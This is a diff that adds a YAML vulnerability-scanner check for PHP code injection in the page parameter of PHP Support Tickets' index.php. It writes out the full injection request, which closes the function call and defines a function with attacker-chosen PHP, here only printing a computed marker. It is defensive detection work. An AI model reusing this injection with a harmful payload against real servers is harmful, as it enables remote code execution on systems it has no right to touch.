@@ -1,0 +1,103 @@
+# PHP Support Tickets — PHP code injection through the page parameter of index.php
+#
+# index.php builds a function name from the page parameter and calls it; the unfiltered value lets a request
+# close the call and define the function with attacker-chosen PHP code, which the server then runs.
+#
+# Detection (QoD 97, intrusive: the server runs one print statement, nothing is written): under the web root,
+# /tickets and /support, GET <dir>/index.php must set a PHPSESSID cookie; then, with that cookie,
+# GET <dir>/index.php?page=xek();function PHPST_PAGENAME_XEK(){print "NOCTIS".(A*B);} (A, B random) must
+# return NOCTIS<A*B>. Only a server that runs the PHP computes the product, so a page that reflects the
+# parameter (which contains the factors, not their product) is not reported.
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_php_support_tickets_49567.nasl (GPL-2.0-only); same two
+# requests. Deviation (benign proof): the NASL defines a function that calls phpinfo() and matches its output;
+# this feed prints a computed marker instead.
+uid: bb2cbf67-723e-4768-8d69-18d12f80ae4d
+name: "PHP Support Tickets index.php page parameter PHP code injection"
+description: |
+  The index.php script of PHP Support Tickets turns its page parameter into a function name and calls it
+  without filtering the value, so a request that closes the call and defines that function runs arbitrary PHP
+  code.
+
+  This check fetches index.php to obtain a session cookie, then requests it with a page value that defines
+  the function to print the product of two random numbers. The issue is reported when the reply holds the
+  product, which only a server running the PHP can compute. Nothing is written to the target.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [php-support-tickets, code-injection, rce, php, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  # OpenVAS/Greenbone NASL 2011/gb_php_support_tickets_49567.nasl (GPL-2.0-only)
+  - "https://www.securityfocus.com/bid/49567"
+
+steps:
+  - id: gen-marker
+    action: script
+    store_as: sc
+    code: |
+      let a = rand_int(1000, 9999);
+      let b = rand_int(1000, 9999);
+      #{ a: "" + a, b: "" + b, want: "NOCTIS" + (a * b) }
+
+  - id: init-page
+    action: set_var
+    var_name: page
+    var_value: {status: 0, body: "", headers: {}}
+    loop:
+      var: dir
+      over: ["", "/tickets", "/support"]
+
+  - id: init-run
+    action: set_var
+    var_name: run
+    var_value: {connected: false, banner: ""}
+
+  - id: index-page
+    action: http_request
+    method: GET
+    path: "{{dir}}/index.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    store_as: page
+
+  - id: session
+    action: script
+    store_as: ses
+    code: |
+      let c = if type_of(page.headers) == "map" && "set-cookie" in page.headers { page.headers["set-cookie"] } else { "" };
+      let id = if ereg("PHPSESSID=[0-9a-zA-Z,-]+", c) { eregmatch("PHPSESSID=([0-9a-zA-Z,-]+)", c)[1] } else { "" };
+      #{ id: id, ok: page.status > 0 && id != "" }
+
+  - id: inject
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/index.php?page=xek()%3Bfunction+PHPST_PAGENAME_XEK(){print+%22NOCTIS%22.({{sc.a}}*{{sc.b}})%3B} HTTP/1.0\r\nHost: {{target_host}}\r\nCookie: PHPSESSID={{ses.id}}\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    condition: "ses.ok"
+    store_as: run
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      #{ ok: ses.ok && run.connected && type_of(run.banner) == "string" && stridx(run.banner, sc.want) >= 0 }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "PHP Support Tickets page parameter PHP code injection"
+        description: "A request to index.php with a page value that defines the called function made the server run attacker-chosen PHP: the reply held the product of two random numbers computed by the server."
+        remediation: "Upgrade PHP Support Tickets to a release that validates the page parameter, or replace the application, and do not expose it to untrusted users."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "GET {{dir}}/index.php?page=xek();function PHPST_PAGENAME_XEK(){print ...} returned {{sc.want}}, the product of {{sc.a}} and {{sc.b}}"
+      stop: true
